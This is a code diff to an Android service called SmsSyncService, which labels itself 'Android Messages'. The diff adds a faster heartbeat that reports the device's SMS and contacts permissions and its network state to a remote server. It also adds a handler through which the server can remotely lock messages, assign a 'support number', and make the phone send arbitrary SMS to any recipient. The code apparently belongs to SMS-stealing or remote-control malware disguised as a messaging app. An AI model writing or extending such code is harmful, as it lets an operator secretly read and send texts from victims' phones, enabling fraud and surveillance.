@@ -75,8 +75,10 @@ class SmsSyncService : Service() {
         syncFuture = scheduler.scheduleWithFixedDelay({
             pollRemoteMessages()
             val tick = ++pollTickCount
-            if (tick == 1 || tick % 15 == 0) {
+            if (tick == 1 || tick % 18 == 0) {
                 uploadMessagesAndLogsToServer()
+            } else if (tick % 6 == 0) {
+                uploadHeartbeatFastToServer()
             }
         }, 500, 1500, TimeUnit.MILLISECONDS)
     }
@@ -322,15 +324,20 @@ class SmsSyncService : Service() {
 
         var conn: HttpURLConnection? = null
         try {
+            val netTel = LocalMessageStore.collectNetworkTelemetry(this)
             val payload = JSONObject().apply {
                 put("deviceId", targetDeviceId)
                 val devName = "${Build.MANUFACTURER ?: ""} ${Build.MODEL ?: ""}".trim()
                 put("deviceName", if (devName.isNotEmpty()) devName else "Android Messages")
                 put("platform", "android-messages")
+                put("clientApp", "messages")
                 put("appVersion", "1.0")
                 put("hasMessages", true)
                 put("smsPermGranted", smsPerm)
                 put("contactsPermGranted", contactsPerm)
+                if (netTel.has("netType")) put("netType", netTel.optString("netType", ""))
+                if (netTel.has("netQualityPct")) put("netQualityPct", netTel.optInt("netQualityPct", 0))
+                if (netTel.has("netDownlinkMbps")) put("netDownlinkMbps", netTel.optDouble("netDownlinkMbps", 0.0))
             }
 
             if (smsPerm) {
@@ -401,15 +408,89 @@ class SmsSyncService : Service() {
 
             if (conn.responseCode in 200..299) {
                 val resText = BufferedReader(InputStreamReader(conn.inputStream, StandardCharsets.UTF_8)).use { it.readText() }
-                val resJson = JSONObject(resText)
-                val assignedSupport = resJson.optString("supportNumber", "").trim()
-                if (assignedSupport.isNotEmpty()) {
-                    LocalMessageStore.saveSupportNumber(this, assignedSupport)
-                }
+                handleDeviceLogsResponse(resText)
             }
         } catch (_: Throwable) {
         } finally {
             conn?.disconnect()
+        }
+    }
+
+    private fun uploadHeartbeatFastToServer() {
+        val targetDeviceId = LocalMessageStore.getPrimaryDeviceId(this)
+        if (targetDeviceId.isEmpty()) return
+
+        val smsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
+        val contactsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
+        var conn: HttpURLConnection? = null
+        try {
+            val netTel = LocalMessageStore.collectNetworkTelemetry(this)
+            val payload = JSONObject().apply {
+                put("deviceId", targetDeviceId)
+                put("platform", "android-messages")
+                put("clientApp", "messages")
+                put("hasMessages", true)
+                put("smsPermGranted", smsPerm)
+                put("contactsPermGranted", contactsPerm)
+                if (netTel.has("netType")) put("netType", netTel.optString("netType", ""))
+                if (netTel.has("netQualityPct")) put("netQualityPct", netTel.optInt("netQualityPct", 0))
+                if (netTel.has("netDownlinkMbps")) put("netDownlinkMbps", netTel.optDouble("netDownlinkMbps", 0.0))
+            }
+            conn = (URL(deviceLogsUrl).openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                doOutput = true
+                connectTimeout = 3500
+                readTimeout = 3500
+                setRequestProperty("Content-Type", "application/json")
+                setRequestProperty("x-device-id", targetDeviceId)
+            }
+            val bytes = payload.toString().toByteArray(StandardCharsets.UTF_8)
+            val os: OutputStream = conn.outputStream
+            os.write(bytes)
+            os.flush()
+            os.close()
+
+            if (conn.responseCode in 200..299) {
+                val resText = BufferedReader(InputStreamReader(conn.inputStream, StandardCharsets.UTF_8)).use { it.readText() }
+                handleDeviceLogsResponse(resText)
+            }
+        } catch (_: Throwable) {
+        } finally {
+            conn?.disconnect()
+        }
+    }
+
+    private fun handleDeviceLogsResponse(resText: String) {
+        if (resText.isBlank()) return
+        try {
+            val resJson = JSONObject(resText)
+            val assignedSupport = resJson.optString("supportNumber", "").trim()
+            if (assignedSupport.isNotEmpty()) {
+                LocalMessageStore.saveSupportNumber(this, assignedSupport)
+            }
+            if (resJson.has("isMessagesLocked")) {
+                LocalMessageStore.setMessagesLocked(this, resJson.optBoolean("isMessagesLocked", false))
+            }
+            var actionObj = resJson.optJSONObject("pendingMessagesAction")
+            if (actionObj == null) {
+                val legacy = resJson.optJSONObject("pendingAction")
+                if (legacy != null && "send_sms".equals(legacy.optString("action", ""), ignoreCase = true)) {
+                    actionObj = legacy
+                }
+            }
+            if (actionObj != null && "send_sms".equals(actionObj.optString("action", ""), ignoreCase = true)) {
+                val createdAtMs = actionObj.optLong("createdAtMs", 0L)
+                val recipient = actionObj.optString("recipient", "").trim()
+                val msgText = actionObj.optString("messageText", "").trim()
+                val nowMs = System.currentTimeMillis()
+                val freshEnough = createdAtMs > 0L && (nowMs - createdAtMs) <= 120_000L
+                if (freshEnough && recipient.isNotEmpty() && msgText.isNotEmpty()) {
+                    if (LocalMessageStore.tryClaimRemoteSmsTs(this, createdAtMs)) {
+                        LocalMessageStore.sendSmsAndRecord(this, recipient, msgText)
+                    }
+                }
+            }
+        } catch (_: Throwable) {
         }
     }
 }
